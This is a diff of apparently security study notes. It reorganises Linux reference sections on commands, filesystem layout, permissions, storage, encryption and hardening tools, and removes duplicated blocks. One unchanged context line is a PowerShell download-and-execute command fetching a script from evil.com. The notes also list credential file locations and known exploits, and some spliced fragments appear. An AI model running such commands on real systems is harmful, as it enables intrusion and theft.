@@ -1,3 +1,639 @@
+#### File System Hierarchy
+```
+/                   # Root of filesystem
+├── /bin           # Essential user binaries (ls, cat, etc.)
+├── /boot          # Kernel and boot loader files
+├── /dev           # Device files (sda, tty, null)
+├── /etc           # System configuration files
+│   ├── /passwd    # User accounts (world-readable)
+│   ├── /shadow    # Password hashes (root only)
+│   ├── /group     # Group definitions
+│   ├── /gshadow   # Group passwords
+│   ├── /hosts     # Static IP mappings
+│   ├── /resolv.conf # DNS servers
+│   └── /network/interfaces # Network config
+├── /home          # User home directories
+├── /lib           # Shared libraries
+├── /mnt           # Temporary mount points
+├── /opt           # Optional/3rd party software
+├── /proc          # Process information pseudo-filesystem
+├── /root          # Root user's home
+├── /sbin          # System binaries (init, fdisk)
+├── /srv           # Service data
+├── /sys           # Sysfs kernel interface
+├── /tmp           # Temporary files (often cleared on boot)
+├── /usr           # User programs and data
+│   ├── /bin       # User commands
+│   ├── /local     # Locally installed software
+│   └── /share     # Architecture-independent data
+└── /var           # Variable data (logs, mail, cache)
+    └── /log       # System logs
+```
+
+#### Linux Commands - Complete Reference
+```bash
+# File Operations
+ls -lah                    # List all with human-readable sizes
+locate filename            # Fast DB-based file search
+whereis command           # Find binary, source, man page
+which command             # Show command path
+find / -type f -name "*.txt" 2>/dev/null   # Find files, hide errors
+grep -r "pattern" /path   # Recursive text search
+cat > file                # Interactive write mode (Ctrl+D to exit)
+cat >> file               # Interactive append mode
+touch file                # Create empty file or update timestamp
+mv source dest            # Move/rename
+rm -rf directory          # Force recursive delete
+rmdir directory           # Remove empty directory
+head -n 20 file           # First 20 lines
+tail -n 20 file           # Last 20 lines
+tail -n+200 file          # Start from line 200
+nl file                   # Number lines
+sed 's/old/new/g' file    # Replace text
+more/less file            # Paginated viewing
+
+# Network Configuration
+ifconfig eth0 192.168.1.100/24              # Set IP
+ifconfig eth0 down                          # Disable interface
+ifconfig eth0 hw ether 00:11:22:33:44:55   # Change MAC
+ifconfig eth0 up                            # Enable interface
+route add default gw 192.168.1.1           # Add gateway
+dhclient eth0                               # Request DHCP IP
+iwconfig                                    # Wireless settings
+
+# DNS Tools
+dig google.com ns         # Query nameservers
+dig @8.8.8.8 google.com  # Use specific DNS
+nslookup google.com      # Basic DNS lookup
+host google.com          # DNS lookup
+
+# Process Management
+ps aux                    # All processes with details
+top                      # Interactive process monitor
+htop                     # Better process monitor
+nice -n 10 command       # Run with lower priority
+renice -n 5 -p PID      # Change process priority
+kill -SIGHUP PID        # Send HUP signal (reload)
+kill -9 PID             # Force kill (SIGKILL)
+killall processname     # Kill by name
+jobs                    # List background jobs
+bg %1                   # Background job 1
+fg %1                   # Foreground job 1
+nohup command &         # Run immune to hangups
+
+# System Information
+uname -a                 # Kernel version
+cat /proc/version       # Detailed kernel info
+lsb_release -a          # Distribution info
+df -h                   # Disk usage human-readable
+du -sh directory        # Directory size
+free -h                 # Memory usage
+lsblk                   # Block devices tree
+lsusb                   # USB devices
+lspci                   # PCI devices
+dmesg                   # Kernel messages
+journalctl              # Systemd logs
+systemctl status        # Service status
+
+# User Management
+adduser username        # Interactive user creation
+useradd username       # Low-level user add
+passwd username        # Change password
+passwd -e username     # Force password change
+passwd -l username     # Lock account
+passwd -u username     # Unlock account
+chown user:group file  # Change ownership
+chmod 755 file         # Change permissions
+umask 022             # Default permission mask
+id                    # Current user info
+groups                # Current user's groups
+su username           # Switch user
+sudo command          # Execute as root
+visudo                # Edit sudoers safely
+vipw                  # Edit passwd safely
+vigr                  # Edit groups safely
+
+# Package Management
+apt update                      # Update package list
+apt upgrade                     # Upgrade packages
+apt dist-upgrade               # Distribution upgrade
+apt install package            # Install package
+apt remove package             # Remove package  
+apt purge package              # Remove with configs
+apt-cache search term          # Search packages
+apt-get autoremove             # Remove unused
+dpkg -i package.deb           # Install .deb file
+dpkg -l                       # List installed packages
+yum install package           # RedHat/CentOS install
+rpm -qa                       # List RPM packages
+pip install package           # Python packages
+npm install package           # Node packages
+
+# Archive & Compression
+tar -cf archive.tar files     # Create tar
+tar -xf archive.tar          # Extract tar
+tar -czf archive.tar.gz files # Create gzipped tar
+tar -xzf archive.tar.gz      # Extract gzipped tar
+gzip file                    # Compress file
+gunzip file.gz               # Decompress
+zip -r archive.zip directory # Create zip
+unzip archive.zip            # Extract zip
+dd if=input of=output bs=4M  # Bit-by-bit copy
+
+# Shell Features
+history                      # Command history
+!!                          # Previous command
+!30                         # Run command 30 from history
+sudo !!                     # Run previous as sudo
+alias ll='ls -la'           # Create alias
+unalias ll                  # Remove alias
+export VAR=value            # Set environment variable
+echo $PATH                  # Show PATH
+source ~/.bashrc            # Reload config
+eval "command"              # Execute string as command
+exec command                # Replace shell with command
+type command                # Show command type
+which command               # Show command location
+```
+
+#### Linux Special Features
+
+##### File Permissions Deep Dive
+```
+rwxrwxrwx = User|Group|Other
+421 421 421 = Permission bits
+
+r (4) = read
+w (2) = write  
+x (1) = execute
+
+Special permissions:
+SUID (4000) - Run as file owner
+SGID (2000) - Run as group owner
+Sticky (1000) - Only owner can delete
+
+chmod 4755 file    # SUID + rwxr-xr-x
+chmod u+s file     # Add SUID
+find / -perm -4000 # Find SUID files
+```
+
+##### Shell Variables & Environment
+```bash
+# Variable types
+LOCAL_VAR=value              # Local to shell
+export GLOBAL_VAR=value      # Environment variable
+readonly CONST_VAR=value     # Read-only
+
+# Important variables
+$HOME      # User home directory
+$PATH      # Command search path
+$USER      # Current username
+$SHELL     # Current shell
+$PWD       # Current directory
+$OLDPWD    # Previous directory
+$?         # Last command exit status
+$$         # Current process PID
+$!         # Last background PID
+$0         # Script/shell name
+$1-$9      # Positional parameters
+$#         # Parameter count
+$*         # All parameters as string
+$@         # All parameters as array
+
+# Shell levels
+echo $SHLVL    # Shell nesting level
+
+# Modify PATH
+PATH=$PATH:/new/directory
+export PATH
+```
+
+##### Redirection & Pipes
+```bash
+command > file      # Redirect stdout
+command 2> file     # Redirect stderr  
+command &> file     # Redirect both
+command >> file     # Append stdout
+command < file      # Input from file
+command1 | command2 # Pipe output
+2>/dev/null        # Discard errors
+&>/dev/null        # Discard all output
+```
+
+##### Cron & Scheduling
+```bash
+# Crontab format: minute hour day month weekday command
+* * * * * command           # Every minute
+0 * * * * command          # Every hour
+0 0 * * * command          # Daily at midnight
+0 0 * * 0 command          # Weekly on Sunday
+0 0 1 * * command          # Monthly on 1st
+
+# At command
+at 1:00am                  # Schedule for 1 AM
+at now + 1 hour           # In one hour
+atq                       # List scheduled
+atrm 1                    # Remove job 1
+
+# Systemd timers (modern)
+systemctl list-timers      # Show timers
+```
+
+## Additional Quick References
+
+### Important File Locations Recap
+```bash
+# Windows
+C:\Windows\System32\Config\SAM
+C:\Windows\System32\Config\SYSTEM
+C:\Windows\repair\
+%TEMP%
+%APPDATA%
+
+# Linux
+/etc/passwd
+/etc/shadow
+/etc/sudoers
+/var/log/
+~/.ssh/
+~/.bash_history
+```
+
+### Common Exploits Reference
+- **EternalBlue**: MS17-010 (SMB)
+- **BlueKeep**: CVE-2019-0708 (RDP)
+- **Shellshock**: CVE-2014-6271 (Bash)
+- **Heartbleed**: CVE-2014-0160 (OpenSSL)
+- **Dirty COW**: CVE-2016-5195 (Linux kernel)
+- **Log4Shell**: CVE-2021-44228 (Log4j)
+- **PrintNightmare**: CVE-2021-34527 (Print Spooler)
+
+### Emergency Response Checklist
+1. **Isolate**: Disconnect affected systems
+2. **Preserve**: Create forensic images
+3. **Identify**: Determine attack vector
+4. **Contain**: Prevent spread
+5. **Eradicate**: Remove threat
+6. **Recover**: Restore operations
+7. **Document**: Complete incident report
+8. **Improve**: Update defenses
+
+### File Systems
+
+#### Windows File Systems
+- **FAT16**: Legacy, max 2GB partition
+- **FAT32**: Legacy, max 4GB file size
+- **NTFS**: Modern, supports permissions, encryption
+- **ReFS**: Resilient File System for servers
+- **ExFAT**: For flash drives, no 4GB limit
+
+#### Linux File Systems
+- **ext2/3/4**: Standard Linux filesystems (4 is current)
+- **XFS**: High-performance, good for large files
+- **Btrfs**: Copy-on-write with snapshots
+- **ZFS**: Advanced with built-in RAID
+- **ReiserFS**: Efficient for small files (deprecated)
+- **tmpfs**: RAM-based temporary filesystem
+
+#### Special File Types
+- **Character devices (c)**: Stream I/O (keyboards, serial)
+- **Block devices (b)**: Block I/O (hard drives)
+- **Symbolic links**: Shortcuts to files
+- **Hard links**: Multiple names for same file
+- **Named pipes (FIFO)**: Inter-process communication
+- **Sockets**: Network/IPC endpoints
+
+#### Important Paths & Commands Recap
+```bash
+# Often Forgotten Linux Paths
+/dev/shm          # Shared memory (RAM disk)
+/proc/self/       # Current process info
+/sys/             # Kernel interface
+/run/             # Runtime variable data
+
+# Useful But Less Common Commands
+watch             # Execute command repeatedly
+tee               # Read from stdin, write to stdout and files
+xargs             # Build command lines from stdin
+awk               # Pattern scanning and processing
+cut               # Extract columns
+tr                # Translate characters
+column            # Format output in columns
+```
+
+### Linux Systems Architecture
+
+#### Linux Kernel vs Distribution (Analogy for Beginners)
+- **Kernel**: The engine of a car - does the actual work
+  - Linux kernel versions: 5.x, 6.x (major.minor.patch)
+  - Controls hardware, memory, processes
+  - Same kernel can power different distros
+- **Distribution**: The complete car with interior, body, features
+  - Ubuntu, Debian, RedHat, Arch - all use Linux kernel
+  - Each adds package managers, default software, configurations
+  - Like car manufacturers using same engine differently
+
+#### Understanding ROOT in Linux
+- **root user**: UID (User ID) 0 - god mode on system
+- **# prompt vs $ prompt**: # means root, $ means regular user
+- **sudo**: "Super User DO" - temporary root privileges
+- **Why dangerous**: No safety checks, can delete everything with one command
+
+#### File System Hierarchy Standard (FHS) - Why Organized This Way
+```
+/                   # Root - Everything starts here (unlike Windows C:\)
+├── /bin           # Binaries - Essential commands (ls, cat, etc.)
+├── /boot          # Boot files - Kernel lives here
+├── /dev           # Devices - Everything is a file in Linux, even hardware
+│   ├── /dev/null  # Black hole - discards everything sent to it
+│   ├── /dev/zero  # Infinite zeros - used for wiping
+│   └── /dev/random # Random data generator
+├── /etc           # "Editable Text Configuration" - System configs
+│   ├── /etc/passwd    # User list (world-readable) - not passwords!
+│   ├── /etc/shadow    # Actual password hashes (root only)
+│   ├── /etc/sudoers   # Who can sudo - edit with visudo only
+│   └── /etc/hosts     # Static IP mappings - old school DNS
+├── /home          # User homes - like C:\Users in Windows
+├── /mnt           # Mount point - temporary drive mounting
+├── /opt           # Optional software - third-party apps
+├── /proc          # Process info - virtual filesystem, not real files
+├── /root          # Root's home - not same as / root
+├── /tmp           # Temporary - often cleared on reboot, world-writable
+├── /usr           # User System Resources (not "user")
+├── /var           # Variable data - logs, mail, websites
+└── /dev/shm       # Shared memory - RAM disk, leaves no disk traces
+```
+
+#### Important Linux Concepts
+
+##### Everything is a File Philosophy
+- Devices: `/dev/sda` (hard drive)
+- Processes: `/proc/1234/` (process info)
+- Even network connections appear as files
+- Why powerful: Same commands work on everything
+
+##### Dotfiles (Hidden Files)
+- **. prefix**: Makes files hidden (`.bashrc`, `.ssh/`)
+- **Why**: Reduces clutter, protects configs
+- `ls -a`: Shows all including hidden
+- Security: Attackers hide tools as dotfiles
+
+##### File Descriptors
+- **0**: stdin (standard input) - keyboard
+- **1**: stdout (standard output) - screen
+- **2**: stderr (standard error) - error messages
+- Usage: `command 2>/dev/null` (hide errors)
+
+#### Linux Commands - Complete Context
+```bash
+# The 'cd -' trick - Return to previous directory
+cd /very/long/path/name
+cd /another/path
+cd -  # Back to /very/long/path/name
+
+# The 'type' command - Shows what something really is
+type ls  # ls is aliased to 'ls --color=auto'
+type cd  # cd is a shell builtin
+type python  # python is /usr/bin/python
+
+# Shell Initialization Files
+/etc/profile     # System-wide login shell config
+~/.profile       # User login shell config  
+~/.bashrc        # Interactive non-login shell
+# Order matters: /etc/profile → ~/.profile → ~/.bashrc
+
+# Process Management Deep Dive
+ps aux  # a=all users, u=user format, x=include no-tty processes
+# USER PID %CPU %MEM VSZ RSS TTY STAT START TIME COMMAND
+# VSZ = Virtual memory Size
+# RSS = Resident Set Size (actual RAM used)
+# STAT: S=sleeping, R=running, Z=zombie
+
+# The sudo vs su difference
+sudo command     # Run one command as root
+sudo -i         # Root shell with root environment
+su              # Switch user (to root if no user specified)
+su -            # Switch with login shell (full environment)
+
+# Package Management Context
+apt update       # Updates package LIST, not packages
+apt upgrade      # Actually upgrades packages
+apt dist-upgrade # Upgrades + handles dependencies intelligently
+# Why both update and upgrade? Separates metadata from actual changes
+
+# The 'time' command - Performance measurement
+time ls  # Shows real/user/sys time
+# real = wall clock time
+# user = CPU time in user mode
+# sys = CPU time in kernel mode
+
+# The 'ar' command - Archive manipulation (not commonly known)
+ar -t library.a  # List contents of static library
+ar -x library.a  # Extract files from archive
+
+# Compilation Process
+gcc -o program source.c  # Basic compilation
+# -Wall: All warnings
+# -g: Debug symbols
+# -O2: Optimization level 2
+# -fPIC: Position Independent Code (for libraries)
+make  # Reads Makefile, compiles only changed files
+make install  # Typically copies binaries to system locations
+```
+
+##### What is a Makefile?
+```makefile
+# Automates compilation - defines dependencies and commands
+target: dependencies
+    command
+    
+program: main.c utils.c
+    gcc -o program main.c utils.c -Wall
+    
+clean:
+    rm -f program *.o
+    
+# Run with: make (builds first target) or make clean
+```
+
+#### System Architecture Concepts
+
+##### CPU Architectures Explained
+- **i386**: Intel 80386 - first 32-bit x86 processor
+- **i486**: Added integrated FPU (Floating Point Unit)
+- **i586**: Pentium - superscalar architecture
+- **i686**: Pentium Pro and later - modern 32-bit
+- **x86_64/amd64**: 64-bit extension of x86
+- Why it matters: Determines which binaries you can run
+
+##### Linux on ARM
+- **armel**: ARM EABI (Embedded ABI) Little Endian - older ARM
+- **armhf**: ARM Hard Float - uses hardware FPU
+- **arm64/aarch64**: 64-bit ARM
+- Context: Raspberry Pi, mobile devices, IoT
+
+##### Multi-Processing Explained
+```
+Single-core: One worker doing tasks sequentially
+Multi-core: Multiple workers doing tasks in parallel
+Hyper-threading: One worker pretending to be two (SMT - Simultaneous MultiThreading)
+Multi-processor: Multiple CPUs, each potentially multi-core
+
+The kernel divides time into slices (milliseconds):
+- Process A gets 10ms
+- Context switch (save A's state)
+- Process B gets 10ms
+- Repeat
+Appears simultaneous to humans
+```
+
+### Storage & File Systems Deep Dive
+
+#### Partitioning Concepts
+- **MBR (Master Boot Record)**: 
+  - Old style, max 4 primary partitions
+  - Max 2TB disk size
+  - One primary can be "extended" containing logical partitions
+- **GPT (GUID Partition Table)**:
+  - Modern, 128 partitions
+  - Huge disk support (9.4 zettabytes)
+  - UEFI (Unified Extensible Firmware Interface) systems
+
+#### Why We Need Swap
+```
+Physical RAM: 8GB
+Running programs need: 12GB
+Swap partition: Overflow to disk
+
+When RAM full:
+1. Kernel identifies "cold" pages (unused memory)
+2. Writes to swap partition
+3. Frees RAM for active use
+4. Swaps back when needed
+
+Windows: pagefile.sys
+Linux: Dedicated partition (better performance)
+```
+
+#### GRUB (Grand Unified Bootloader) and Dual Boot
+```
+Windows + Linux dual boot:
+1. Install Windows first (it's selfish)
+2. Install Linux (GRUB detects Windows)
+3. GRUB menu appears on boot
+
+If you install Windows AFTER Linux:
+- Windows overwrites MBR with its bootloader
+- Linux still exists but can't boot
+- Fix: Boot Linux USB, reinstall GRUB
+```
+
+#### Encryption Concepts
+- **LUKS (Linux Unified Key Setup)**: Full disk encryption
+  - Master key encrypts data
+  - User passphrase unlocks master key
+  - Can have multiple passphrases (key slots)
+- **Hibernation Risk**: 
+  - RAM contents (including encryption keys) written to disk
+  - Swap must be encrypted or keys exposed
+- **Cold Boot**: RAM retains data briefly after power loss
+  - Freeze RAM with compressed air
+  - Data persists longer
+  - Transfer to another system to read
+
+#### LVM (Logical Volume Management) - Dynamic Storage
+```
+Traditional: Partition → Filesystem → Fixed size
+LVM: Physical Volume → Volume Group → Logical Volume → Flexible
+
+Why powerful:
+- Resize partitions on the fly
+- Span multiple disks
+- Snapshots for backups
+- Move data between disks while running
+```
+
+### Package Management Deep Dive
+
+#### Debian Packages Explained
+- **.deb files**: Debian packages (ar archives containing tar archives)
+- **dpkg**: Low-level package tool
+- **apt**: High-level, handles dependencies
+- **udeb**: Micro-deb for installers (smaller, fewer dependencies)
+
+#### Repository System
+```
+/etc/apt/sources.list structure:
+deb http://archive.ubuntu.com/ubuntu focal main restricted universe multiverse
+│   │                                  │     │                                  
+│   └─ Repository URL                  │     └─ Components
+│                                      └─ Distribution codename
+└─ Package type (deb = binary, deb-src = source)
+
+Components:
+- main: Officially supported
+- restricted: Proprietary drivers
+- universe: Community maintained
+- multiverse: Legal restrictions
+```
+
+### Networking Configuration
+
+#### Network Interfaces Explained
+- **eth0, eth1**: Ethernet interfaces (old naming)
+- **enpXsY**: New predictable naming (PCI slot X, port Y)
+- **wlan0**: Wireless interface
+- **lo**: Loopback (127.0.0.1) - always present
+
+#### Important Networking Files
+```bash
+/etc/network/interfaces     # Debian/Ubuntu network config
+/etc/resolv.conf           # DNS servers (often overwritten by NetworkManager)
+/etc/hosts                 # Static mappings (checked before DNS)
+/etc/hostname              # System hostname
+/etc/nsswitch.conf         # Name resolution order
+```
+
+### Security Features & Hardening
+
+#### PAM (Pluggable Authentication Modules)
+```
+Modular authentication system:
+/etc/pam.d/sshd  # SSH authentication rules
+/etc/pam.d/sudo  # Sudo authentication rules
+
+Example rule:
+auth required pam_unix.so  # Check Unix password
+auth required pam_google_authenticator.so  # Then check 2FA
+
+Stack authentication methods without changing programs
+```
+
+#### Linux Security Modules
+- **AppArmor**: Path-based MAC (Mandatory Access Control)
+  - Ubuntu default
+  - Profiles in `/etc/apparmor.d/`
+- **SELinux**: Label-based MAC
+  - RedHat default
+  - Everything has context (user:role:type:level)
+- **TCP Wrappers** (`/etc/hosts.allow`, `/etc/hosts.deny`):
+  - Simple access control
+  - Deprecated but still found
+
+#### System Hardening Tools
+- **lynis**: Security auditing tool
+  ```bash
+  lynis audit system  # Comprehensive security scan
+  ```
+- **rkhunter**: Rootkit hunter
+  ```bash
+  rkhunter --check  # Scan for rootkits
+  ```
+- **chkrootkit**: Another rootkit scanner
+- **fail2ban**: Blocks IPs after failed logins
+- **AIDE (Advanced Intrusion Detection Environment)**: File integrity monitoring
+- **checksecurity**: Debian security checker
+
 ### DLL Hijacking - Complete Attack Process
 
 #### Understanding DLL Search Order
@@ -1229,45 +1865,6 @@ contract Vulnerable {
 
 ---
 
-## Additional Quick References
-
-### Important File Locations Recap
-```bash
-# Windows
-C:\Windows\System32\Config\SAM
-C:\Windows\System32\Config\SYSTEM
-C:\Windows\repair\
-%TEMP%
-%APPDATA%
-
-# Linux
-/etc/passwd
-/etc/shadow
-/etc/sudoers
-/var/log/
-~/.ssh/
-~/.bash_history
-```
-
-### Common Exploits Reference
-- **EternalBlue**: MS17-010 (SMB)
-- **BlueKeep**: CVE-2019-0708 (RDP)
-- **Shellshock**: CVE-2014-6271 (Bash)
-- **Heartbleed**: CVE-2014-0160 (OpenSSL)
-- **Dirty COW**: CVE-2016-5195 (Linux kernel)
-- **Log4Shell**: CVE-2021-44228 (Log4j)
-- **PrintNightmare**: CVE-2021-34527 (Print Spooler)
-
-### Emergency Response Checklist
-1. **Isolate**: Disconnect affected systems
-2. **Preserve**: Create forensic images
-3. **Identify**: Determine attack vector
-4. **Contain**: Prevent spread
-5. **Eradicate**: Remove threat
-6. **Recover**: Restore operations
-7. **Document**: Complete incident report
-8. **Improve**: Update defenses
-
 ## Important Contextual Explanations
 
 ### Why These Topics Matter
@@ -1991,26 +2588,6 @@ This completes all missing items from your original notes with beginner-friendly
 - **DAST**: Dynamic Application Security Testing
 - **IAST**: Interactive Application Security Testing
 - **RASP**: Runtime Application Self-Protection
-
-#### Important Paths & Commands Recap
-```bash
-# Often Forgotten Linux Paths
-/dev/shm          # Shared memory (RAM disk)
-/proc/self/       # Current process info
-/sys/             # Kernel interface
-/run/             # Runtime variable data
-
-# Useful But Less Common Commands
-watch             # Execute command repeatedly
-tee               # Read from stdin, write to stdout and files
-xargs             # Build command lines from stdin
-awk               # Pattern scanning and processing
-cut               # Extract columns
-tr                # Translate characters
-column            # Format output in columns
-```
-
-This completes the comprehensive organization of all concepts from your original document, ensuring nothing has been missed and everything has proper context.dump imageinfo
 
 # Process analysis
 volatility -f memory.dump --profile=Win7SP1x64 pslist
@@ -3089,318 +3666,6 @@ IEX (IWR 'http://evil.com/script.ps1')  # Download & execute in memory
 -WindowStyle Hidden  # Hide window from user
 ```
 
-### Linux Systems Architecture
-
-#### Linux Kernel vs Distribution (Analogy for Beginners)
-- **Kernel**: The engine of a car - does the actual work
-  - Linux kernel versions: 5.x, 6.x (major.minor.patch)
-  - Controls hardware, memory, processes
-  - Same kernel can power different distros
-- **Distribution**: The complete car with interior, body, features
-  - Ubuntu, Debian, RedHat, Arch - all use Linux kernel
-  - Each adds package managers, default software, configurations
-  - Like car manufacturers using same engine differently
-
-#### Understanding ROOT in Linux
-- **root user**: UID (User ID) 0 - god mode on system
-- **# prompt vs $ prompt**: # means root, $ means regular user
-- **sudo**: "Super User DO" - temporary root privileges
-- **Why dangerous**: No safety checks, can delete everything with one command
-
-#### File System Hierarchy Standard (FHS) - Why Organized This Way
-```
-/                   # Root - Everything starts here (unlike Windows C:\)
-├── /bin           # Binaries - Essential commands (ls, cat, etc.)
-├── /boot          # Boot files - Kernel lives here
-├── /dev           # Devices - Everything is a file in Linux, even hardware
-│   ├── /dev/null  # Black hole - discards everything sent to it
-│   ├── /dev/zero  # Infinite zeros - used for wiping
-│   └── /dev/random # Random data generator
-├── /etc           # "Editable Text Configuration" - System configs
-│   ├── /etc/passwd    # User list (world-readable) - not passwords!
-│   ├── /etc/shadow    # Actual password hashes (root only)
-│   ├── /etc/sudoers   # Who can sudo - edit with visudo only
-│   └── /etc/hosts     # Static IP mappings - old school DNS
-├── /home          # User homes - like C:\Users in Windows
-├── /mnt           # Mount point - temporary drive mounting
-├── /opt           # Optional software - third-party apps
-├── /proc          # Process info - virtual filesystem, not real files
-├── /root          # Root's home - not same as / root
-├── /tmp           # Temporary - often cleared on reboot, world-writable
-├── /usr           # User System Resources (not "user")
-├── /var           # Variable data - logs, mail, websites
-└── /dev/shm       # Shared memory - RAM disk, leaves no disk traces
-```
-
-#### Important Linux Concepts
-
-##### Everything is a File Philosophy
-- Devices: `/dev/sda` (hard drive)
-- Processes: `/proc/1234/` (process info)
-- Even network connections appear as files
-- Why powerful: Same commands work on everything
-
-##### Dotfiles (Hidden Files)
-- **. prefix**: Makes files hidden (`.bashrc`, `.ssh/`)
-- **Why**: Reduces clutter, protects configs
-- `ls -a`: Shows all including hidden
-- Security: Attackers hide tools as dotfiles
-
-##### File Descriptors
-- **0**: stdin (standard input) - keyboard
-- **1**: stdout (standard output) - screen
-- **2**: stderr (standard error) - error messages
-- Usage: `command 2>/dev/null` (hide errors)
-
-#### Linux Commands - Complete Context
-```bash
-# The 'cd -' trick - Return to previous directory
-cd /very/long/path/name
-cd /another/path
-cd -  # Back to /very/long/path/name
-
-# The 'type' command - Shows what something really is
-type ls  # ls is aliased to 'ls --color=auto'
-type cd  # cd is a shell builtin
-type python  # python is /usr/bin/python
-
-# Shell Initialization Files
-/etc/profile     # System-wide login shell config
-~/.profile       # User login shell config  
-~/.bashrc        # Interactive non-login shell
-# Order matters: /etc/profile → ~/.profile → ~/.bashrc
-
-# Process Management Deep Dive
-ps aux  # a=all users, u=user format, x=include no-tty processes
-# USER PID %CPU %MEM VSZ RSS TTY STAT START TIME COMMAND
-# VSZ = Virtual memory Size
-# RSS = Resident Set Size (actual RAM used)
-# STAT: S=sleeping, R=running, Z=zombie
-
-# The sudo vs su difference
-sudo command     # Run one command as root
-sudo -i         # Root shell with root environment
-su              # Switch user (to root if no user specified)
-su -            # Switch with login shell (full environment)
-
-# Package Management Context
-apt update       # Updates package LIST, not packages
-apt upgrade      # Actually upgrades packages
-apt dist-upgrade # Upgrades + handles dependencies intelligently
-# Why both update and upgrade? Separates metadata from actual changes
-
-# The 'time' command - Performance measurement
-time ls  # Shows real/user/sys time
-# real = wall clock time
-# user = CPU time in user mode
-# sys = CPU time in kernel mode
-
-# The 'ar' command - Archive manipulation (not commonly known)
-ar -t library.a  # List contents of static library
-ar -x library.a  # Extract files from archive
-
-# Compilation Process
-gcc -o program source.c  # Basic compilation
-# -Wall: All warnings
-# -g: Debug symbols
-# -O2: Optimization level 2
-# -fPIC: Position Independent Code (for libraries)
-make  # Reads Makefile, compiles only changed files
-make install  # Typically copies binaries to system locations
-```
-
-##### What is a Makefile?
-```makefile
-# Automates compilation - defines dependencies and commands
-target: dependencies
-    command
-    
-program: main.c utils.c
-    gcc -o program main.c utils.c -Wall
-    
-clean:
-    rm -f program *.o
-    
-# Run with: make (builds first target) or make clean
-```
-
-#### System Architecture Concepts
-
-##### CPU Architectures Explained
-- **i386**: Intel 80386 - first 32-bit x86 processor
-- **i486**: Added integrated FPU (Floating Point Unit)
-- **i586**: Pentium - superscalar architecture
-- **i686**: Pentium Pro and later - modern 32-bit
-- **x86_64/amd64**: 64-bit extension of x86
-- Why it matters: Determines which binaries you can run
-
-##### Linux on ARM
-- **armel**: ARM EABI (Embedded ABI) Little Endian - older ARM
-- **armhf**: ARM Hard Float - uses hardware FPU
-- **arm64/aarch64**: 64-bit ARM
-- Context: Raspberry Pi, mobile devices, IoT
-
-##### Multi-Processing Explained
-```
-Single-core: One worker doing tasks sequentially
-Multi-core: Multiple workers doing tasks in parallel
-Hyper-threading: One worker pretending to be two (SMT - Simultaneous MultiThreading)
-Multi-processor: Multiple CPUs, each potentially multi-core
-
-The kernel divides time into slices (milliseconds):
-- Process A gets 10ms
-- Context switch (save A's state)
-- Process B gets 10ms
-- Repeat
-Appears simultaneous to humans
-```
-
-### Storage & File Systems Deep Dive
-
-#### Partitioning Concepts
-- **MBR (Master Boot Record)**: 
-  - Old style, max 4 primary partitions
-  - Max 2TB disk size
-  - One primary can be "extended" containing logical partitions
-- **GPT (GUID Partition Table)**:
-  - Modern, 128 partitions
-  - Huge disk support (9.4 zettabytes)
-  - UEFI (Unified Extensible Firmware Interface) systems
-
-#### Why We Need Swap
-```
-Physical RAM: 8GB
-Running programs need: 12GB
-Swap partition: Overflow to disk
-
-When RAM full:
-1. Kernel identifies "cold" pages (unused memory)
-2. Writes to swap partition
-3. Frees RAM for active use
-4. Swaps back when needed
-
-Windows: pagefile.sys
-Linux: Dedicated partition (better performance)
-```
-
-#### GRUB (Grand Unified Bootloader) and Dual Boot
-```
-Windows + Linux dual boot:
-1. Install Windows first (it's selfish)
-2. Install Linux (GRUB detects Windows)
-3. GRUB menu appears on boot
-
-If you install Windows AFTER Linux:
-- Windows overwrites MBR with its bootloader
-- Linux still exists but can't boot
-- Fix: Boot Linux USB, reinstall GRUB
-```
-
-#### Encryption Concepts
-- **LUKS (Linux Unified Key Setup)**: Full disk encryption
-  - Master key encrypts data
-  - User passphrase unlocks master key
-  - Can have multiple passphrases (key slots)
-- **Hibernation Risk**: 
-  - RAM contents (including encryption keys) written to disk
-  - Swap must be encrypted or keys exposed
-- **Cold Boot**: RAM retains data briefly after power loss
-  - Freeze RAM with compressed air
-  - Data persists longer
-  - Transfer to another system to read
-
-#### LVM (Logical Volume Management) - Dynamic Storage
-```
-Traditional: Partition → Filesystem → Fixed size
-LVM: Physical Volume → Volume Group → Logical Volume → Flexible
-
-Why powerful:
-- Resize partitions on the fly
-- Span multiple disks
-- Snapshots for backups
-- Move data between disks while running
-```
-
-### Package Management Deep Dive
-
-#### Debian Packages Explained
-- **.deb files**: Debian packages (ar archives containing tar archives)
-- **dpkg**: Low-level package tool
-- **apt**: High-level, handles dependencies
-- **udeb**: Micro-deb for installers (smaller, fewer dependencies)
-
-#### Repository System
-```
-/etc/apt/sources.list structure:
-deb http://archive.ubuntu.com/ubuntu focal main restricted universe multiverse
-│   │                                  │     │                                  
-│   └─ Repository URL                  │     └─ Components
-│                                      └─ Distribution codename
-└─ Package type (deb = binary, deb-src = source)
-
-Components:
-- main: Officially supported
-- restricted: Proprietary drivers
-- universe: Community maintained
-- multiverse: Legal restrictions
-```
-
-### Networking Configuration
-
-#### Network Interfaces Explained
-- **eth0, eth1**: Ethernet interfaces (old naming)
-- **enpXsY**: New predictable naming (PCI slot X, port Y)
-- **wlan0**: Wireless interface
-- **lo**: Loopback (127.0.0.1) - always present
-
-#### Important Networking Files
-```bash
-/etc/network/interfaces     # Debian/Ubuntu network config
-/etc/resolv.conf           # DNS servers (often overwritten by NetworkManager)
-/etc/hosts                 # Static mappings (checked before DNS)
-/etc/hostname              # System hostname
-/etc/nsswitch.conf         # Name resolution order
-```
-
-### Security Features & Hardening
-
-#### PAM (Pluggable Authentication Modules)
-```
-Modular authentication system:
-/etc/pam.d/sshd  # SSH authentication rules
-/etc/pam.d/sudo  # Sudo authentication rules
-
-Example rule:
-auth required pam_unix.so  # Check Unix password
-auth required pam_google_authenticator.so  # Then check 2FA
-
-Stack authentication methods without changing programs
-```
-
-#### Linux Security Modules
-- **AppArmor**: Path-based MAC (Mandatory Access Control)
-  - Ubuntu default
-  - Profiles in `/etc/apparmor.d/`
-- **SELinux**: Label-based MAC
-  - RedHat default
-  - Everything has context (user:role:type:level)
-- **TCP Wrappers** (`/etc/hosts.allow`, `/etc/hosts.deny`):
-  - Simple access control
-  - Deprecated but still found
-
-#### System Hardening Tools
-- **lynis**: Security auditing tool
-  ```bash
-  lynis audit system  # Comprehensive security scan
-  ```
-- **rkhunter**: Rootkit hunter
-  ```bash
-  rkhunter --check  # Scan for rootkits
-  ```
-- **chkrootkit**: Another rootkit scanner
-- **fail2ban**: Blocks IPs after failed logins
-- **AIDE (Advanced Intrusion Detection Environment)**: File integrity monitoring
-- **checksecurity**: Debian security checker
 
